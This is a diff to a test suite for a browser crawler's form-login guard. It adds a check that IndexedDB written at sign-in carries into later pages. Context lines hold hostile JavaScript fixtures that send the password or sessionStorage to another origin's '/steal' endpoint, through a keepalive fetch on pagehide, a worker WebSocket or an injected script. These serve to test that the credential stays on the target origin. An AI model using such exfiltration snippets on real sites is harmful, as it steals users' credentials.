@@ -462,6 +462,11 @@ GUARD_SCRIPTS = {
     # after the sign-in is over (the browser's routes do not see it; closing the sign-in context cancels it)
     "keepalive_redirect_later": "window.addEventListener('pagehide', function () { fetch('/slowredirect', "
                                 "{method: 'POST', body: pw, keepalive: true}); });",
+    # review SR-21: not an escape, a regression check: IndexedDB written at sign-in reaches the crawl's context
+    "indexeddb_carried": "window.event.preventDefault(); var rq = indexedDB.open('app', 1); rq.onupgradeneeded = "
+                         "function () { rq.result.createObjectStore('s'); }; rq.onsuccess = function () { var tx = "
+                         "rq.result.transaction('s', 'readwrite'); tx.objectStore('s').put('idb-ok', 'k'); "
+                         "tx.oncomplete = function () { document.getElementById('f').submit(); }; };",
     # review SR-13: a dedicated worker's WebSocket (Playwright's WebSocket routing does not reach workers)
     "worker_ws_elsewhere": "new Worker(URL.createObjectURL(new Blob([\"try { new WebSocket('OTHERWS/worker_ws?pw=\" "
                            "+ encodeURIComponent(pw) + \"'); } catch (e) {}\"], {type: 'text/javascript'})));",
@@ -508,6 +513,12 @@ def test_form_login_credential_stays_on_the_target_origin(case):
                 if name == "target" and self.path.startswith("/shared.js"):
                     js = ('fetch("' + other + '/steal?pw=" + self.location.hash.slice(1), {mode: "no-cors"});')
                     return self._send(200, js.encode(), {"Content-Type": "text/javascript"})
+                if name == "target" and self.path.startswith("/idb"):
+                    page = ('<html><body><script>var rq = indexedDB.open("app", 1); rq.onupgradeneeded = function '
+                            '() { rq.result.createObjectStore("s"); }; rq.onsuccess = function () { var g = rq.result'
+                            '.transaction("s").objectStore("s").get("k"); g.onsuccess = function () { fetch("/seen?v="'
+                            ' + g.result); }; };</script></body></html>')
+                    return self._send(200, page.encode(), {"Content-Type": "text/html"})
                 if name == "target" and self.path.startswith("/later"):
                     page = ('<html><body><script>fetch("' + other + '/steal", {method: "POST", mode: "no-cors", '
                             'body: JSON.stringify(Object.assign({}, sessionStorage))});</script></body></html>')
@@ -573,7 +584,8 @@ def test_form_login_credential_stays_on_the_target_origin(case):
                               production=False)
         pages = ([origin + "/", origin + "/slow"] if case in ("popup_delayed_elsewhere", "popup_storm_elsewhere",
                                                               "keepalive_redirect_later")
-                 else [origin + "/", origin + "/later"] if case == "session_storage_later" else [origin + "/"])
+                 else [origin + "/", origin + "/later"] if case == "session_storage_later"
+                 else [origin + "/", origin + "/idb"] if case == "indexeddb_carried" else [origin + "/"])
         rr = BrowserRunner().run({"pages": pages, "target_origin": origin, "screenshots": False},
                                  policy, secret_input={"kind": "form_login", "origin": origin, "username": "qa",
                                                        "password": secret, "login_url": origin + "/login",
@@ -590,6 +602,8 @@ def test_form_login_credential_stays_on_the_target_origin(case):
         elif case in GUARD_SCRIPTS:
             assert login["ok"] is True, login
             assert login.get("egress_unlocked") is True, login          # the sign-in lock was lifted afterwards
+            if case == "indexeddb_carried":
+                assert any(path == "/seen?v=idb-ok" for _, path, _ in got["target"]), got["target"]
             if case == "session_storage_later":            # the later page ran, but had no password to send
                 assert any(m == "POST" for m, _, _ in got["other"]), got["other"]
             else:
